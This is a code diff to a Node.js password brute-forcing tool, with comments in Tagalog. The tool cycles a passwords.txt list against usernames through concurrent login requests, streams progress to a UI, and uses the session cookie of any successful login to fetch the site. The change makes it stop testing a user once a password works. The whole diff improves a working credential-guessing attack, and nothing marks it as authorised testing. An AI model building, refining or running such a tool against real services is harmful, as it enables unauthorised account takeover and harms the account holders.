@@ -165,7 +165,7 @@ function sendSseEvent(res, eventName, data) {
   res.write(`data: ${JSON.stringify(data)}\n\n`);
 }
 
-// Sinusubukan ang lahat ng passwords para sa ISANG username nang may live progress callback
+// Humihinto agad sa pag-check ng passwords para sa username kapag may nakuha nang success
 async function testAllPasswordsForUser(
   username,
   userIndex,
@@ -177,16 +177,17 @@ async function testAllPasswordsForUser(
   let cursor = 0;
   let successCount = 0;
   let failedCount = 0;
+  let foundForUser = false;
   const matchedList = [];
 
   async function worker() {
-    while (true) {
+    while (!foundForUser) {
       const currentIndex = cursor++;
-      if (currentIndex >= passwords.length) {
+      if (currentIndex >= passwords.length || foundForUser) {
         break;
       }
 
-      const passwordLine = currentIndex + 1; // 1-based line number sa passwords.txt
+      const passwordLine = currentIndex + 1;
       const candidatePassword = passwords[currentIndex];
 
       onProgress({
@@ -201,11 +202,15 @@ async function testAllPasswordsForUser(
 
       try {
         const loginResult = await requestLogin(username, candidatePassword);
+        if (foundForUser) break;
+
         const isValid = evaluateLoginResult(loginResult.data, loginResult.status);
 
         if (isValid) {
+          foundForUser = true;
           await fetchRootHtml(loginResult.cookieString).catch(() => {});
           successCount += 1;
+
           const hit = {
             username,
             password: candidatePassword,
@@ -223,23 +228,16 @@ async function testAllPasswordsForUser(
           failedCount += 1;
         }
       } catch (err) {
-        console.error(
-          `[${username}] Error on password line #${passwordLine}:`,
-          err.message
-        );
-        failedCount += 1;
+        if (!foundForUser) {
+          console.error(
+            `[${username}] Error on password line #${passwordLine}:`,
+            err.message
+          );
+          failedCount += 1;
+        }
       }
 
-      onProgress({
-        type: 'tick',
-        username,
-        userIndex: userIndex + 1,
-        totalUsers,
-        passwordLine,
-        totalPasswords: passwords.length,
-        successCount,
-        failedCount,
-      });
+      if (foundForUser) break;
 
       if (BATCH_DELAY_MS > 0) {
         await sleep(BATCH_DELAY_MS);
@@ -254,10 +252,9 @@ async function testAllPasswordsForUser(
 
   await Promise.all(workers);
 
-  return { successCount, failedCount, matchedList };
+  return { successCount, failedCount, matchedList, foundForUser };
 }
 
-// Live SSE endpoint para makita sa UI ang bawat linya ng passwords.txt habang tumatakbo
 app.get('/api/stream-login', async (req, res) => {
   res.setHeader('Content-Type', 'text/event-stream; charset=utf-8');
   res.setHeader('Cache-Control', 'no-cache, no-transform');
@@ -326,8 +323,6 @@ app.get('/api/stream-login', async (req, res) => {
             totalSuccess,
             totalFailed,
           });
-        } else if (ev.type === 'tick') {
-          // Binibilang nang live sa outer loop
         }
       }
     );
